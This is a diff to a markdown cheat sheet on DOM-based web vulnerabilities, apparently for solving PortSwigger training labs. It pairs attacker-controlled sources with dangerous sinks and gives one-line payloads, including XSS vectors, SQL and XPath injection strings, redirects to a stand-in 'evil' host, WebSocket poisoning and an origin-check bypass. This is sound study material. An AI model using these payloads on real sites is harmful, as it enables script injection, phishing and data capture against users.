@@ -1,66 +1,49 @@
 # DOM-based
 
-## Recon: find sources & sinks first
+Taint flow: find an attacker-controlled **source**, trace it through the JS to a dangerous
+**sink**, then exploit per that sink's row. (DOM-based XSS is in `xss.md`.)
+
+## 1. Recon
 
 ```
 python -m lib.dom.scan <lab-url>
 ```
 
-Fetches the page + its external `.js`, lists every source/sink hit with `file:line`.
-Pair a listed source (attacker input) with a listed sink (dangerous op), then exploit per sink.
+Fetches the page + its external `.js` and lists every source/sink hit with `file:line`.
+Read the code around a sink hit to confirm the source actually reaches it, then jump to §3.
 
-Sources to look for: `location.*` / `document.URL` / `document.referrer` / `document.baseURI`,
-`window.name`, `addEventListener('message')` (`e.data`), `document.cookie`,
-`localStorage`/`sessionStorage`, `history.state`.
+## 2. Sources
 
-## Sink → exploit (PortSwigger order)
+| Source | Control it by |
+|---|---|
+| `location` / `document.URL` / `documentURI` / `URLUnencoded` / `baseURI` | the URL you load: fragment `#…`, query `?…`, path |
+| `document.referrer` | host a page that links to the lab; its URL becomes the referrer |
+| `window.name` | set `window.name` on your page, then navigate/open the lab in it |
+| `document.cookie` | a cookie-manipulation sink, or a cookie set on the same site |
+| `localStorage` / `sessionStorage` / `indexedDB` / `Database` | poison the store via another sink / an earlier page load |
+| `history.state` | `history.pushState`/`replaceState` data read back as a source |
+| web message (`e.data`) | exploit-server `<iframe>` + `postMessage` |
 
-| Vulnerability | Example sink | Exploit | Solver |
+## 3. Sink → exploit
+
+`src` = the attacker source (e.g. `location.hash`). Each cell reads **`payload → result`**:
+put `payload` into `src`.
+
+| # | Class | Sinks (grep for) | Exploit (`payload → result`) |
 |---|---|---|---|
-| DOM XSS | `document.write()` | `<img src=1 onerror=...>`; `document.write` can break out of the current tag | — |
-| Open redirection | `window.location` | external redirect; `javascript:` for same-doc XSS | ✓ `redirect.py` |
-| Cookie manipulation | `document.cookie` | write a cookie that triggers XSS on another page | ✓ `driver (cookie)` |
-| JavaScript injection | `eval()` | inject a JS expression → arbitrary exec (also `Function`, `setTimeout(str)`) | — |
-| Document-domain manipulation | `document.domain` | relax SOP to a parent domain | — |
-| WebSocket-URL poisoning | `WebSocket()` | control the WS URL → attacker endpoint | — |
-| Link manipulation | `element.src` | `.src`/`.href`/`setAttribute` → `javascript:` (href) or attacker URL | — |
-| Web message manipulation | `postMessage()` | `addEventListener('message')` feeds `e.data` to a sink → send a crafted message | ✓ `driver (web-msg-*)` |
-| Ajax request-header manipulation | `setRequestHeader()` | inject a header value into the AJAX request | — |
-| Local file-path manipulation | `FileReader.readAsText()` | control the file/path being read | — |
-| Client-side SQL injection | `ExecuteSql()` | inject into the WebSQL query | — |
-| HTML5-storage manipulation | `sessionStorage.setItem()` | poison stored data later read back as a source | — |
-| Client-side XPath injection | `document.evaluate()` | inject into the XPath expression | — |
-| Client-side JSON injection | `JSON.parse()` | inject JSON that changes the parsed structure | — |
-| DOM-data manipulation | `element.setAttribute()` | control an attribute (`href`/`src` → injection) | — |
-| Denial of service | `RegExp()` | catastrophic-backtracking regex (ReDoS) | — |
-
-Unchecked rows: exploit by hand from the one-liner. Checked rows: run the solver below.
-
-## Running the solver (checked rows)
-
-### Open redirection — `redirect.py`
-
-```
-python portswigger/labs/dom/open-redirection/solve.py <lab-url> <exploit-url>
-```
-
-### Cookie manipulation — `driver (cookie)`
-
-```
-python portswigger/labs/dom/cookie-manipulation/solve.py <lab-url> <exploit-url>
-```
-
-### Web message manipulation — `driver (web-msg-*)`
-
-```
-python portswigger/labs/dom/web-messages/solve.py           <lab-url> <exploit-url>   # innerHTML sink
-python portswigger/labs/dom/web-messages-js-url/solve.py     <lab-url> <exploit-url>   # location.href + indexOf('http:')
-python portswigger/labs/dom/web-messages-json-parse/solve.py <lab-url> <exploit-url>   # JSON.parse → iframe.src
-```
-
-### Also in the driver — DOM clobbering (separate topic)
-
-```
-python portswigger/labs/dom/dom-clobbering/solve.py            <lab-url>                 # clobber-anchor
-python portswigger/labs/dom/dom-clobbering-attributes/solve.py <lab-url> <exploit-url> --path '/post?postId=N'  # clobber-form
-```
+| 1 | Open redirection | `location.*`, `open()`, `element.srcdoc`, `XMLHttpRequest.{open,send}()`, `jQuery.ajax()`, `$.ajax()` | `src=javascript:alert()` → arbitrary JS exec; `src=https://evil/` → off-site redirect (phishing) |
+| 2 | Cookie manipulation | `document.cookie =` | `src=#name=value` → writes a cookie → read back into a sink → arbitrary JS exec |
+| 3 | JavaScript injection | `eval()`, `Function()`, `setTimeout()`, `setInterval()`, `setImmediate()`, `execCommand()`, `execScript()`, `msSetImmediate()`, `range.createContextualFragment()`, `crypto.generateCRMFRequest()` | `src=alert()` → arbitrary JS exec |
+| 4 | Document-domain manipulation | `document.domain =` | `src=parent-domain` → SOP relaxed → script the cross-frame page |
+| 5 | WebSocket-URL poisoning | `new WebSocket()` | `src=wss://evil/` → capture sent data / inject server data into the read sink |
+| 6 | Link manipulation | `element.href/.src/.action =` | `src=javascript:alert()` → arbitrary JS exec; `src=https://evil/` → off-site redirect (phishing) |
+| 7 | Web message manipulation | `innerHTML`/`eval`/`location` (fed by a `message` listener's `e.data`) | `src=<img src=1 onerror=alert()>` / JS expr / `javascript:` URL → arbitrary JS exec; weak `e.origin` check (`indexOf`/`endsWith`) → send from `evil.com.normal.com` |
+| 8 | Ajax request-header manipulation | `XMLHttpRequest.setRequestHeader()`, `.open()`, `.send()`, `jQuery.globalEval()`, `$.globalEval()` | `src=<header value>` → server reflects/acts on the header; `src=alert()` into `globalEval` → arbitrary JS exec |
+| 9 | Local file-path manipulation | `FileReader.readAs{ArrayBuffer,BinaryString,DataURL,Text,File}()`, `root.getFile()` | `src=<file/path>` → read attacker-chosen data (or write a sensitive path) |
+| 10 | Client-side SQL injection | `executeSql()` | `src=' OR 1=1--` → read/alter local DB rows |
+| 11 | HTML5-storage manipulation | `sessionStorage.setItem()`, `localStorage.setItem()` | `src=<payload>` → writes a store key → read back into a sink → arbitrary JS exec |
+| 12 | Client-side XPath injection | `document.evaluate()`, `element.evaluate()` | `src=' or '1'='1` → subvert the query / dump nodes |
+| 13 | Client-side JSON injection | `JSON.parse()`, `jQuery.parseJSON()`, `$.parseJSON()` | `src=<injected JSON>` → alter the parsed structure → subvert logic |
+| 14 | DOM-data manipulation | `script.*`, `element.*`, `document.*`, `history.{pushState,replaceState}()` | `src=<attr value>` → attribute injection (`href`/`src`) / defacement |
+| 15 | Denial of service | `requestFileSystem()`, `RegExp()` | `src=<evil regex>` → ReDoS; quota fill → hang the tab |
+| 16 | DOM clobbering | (no JS sink) `var x = window.x \|\| {}` then `x.prop` used by a sink | `<a id=x name=prop href=…>` → clobbers `window.x` → feeds the sink |
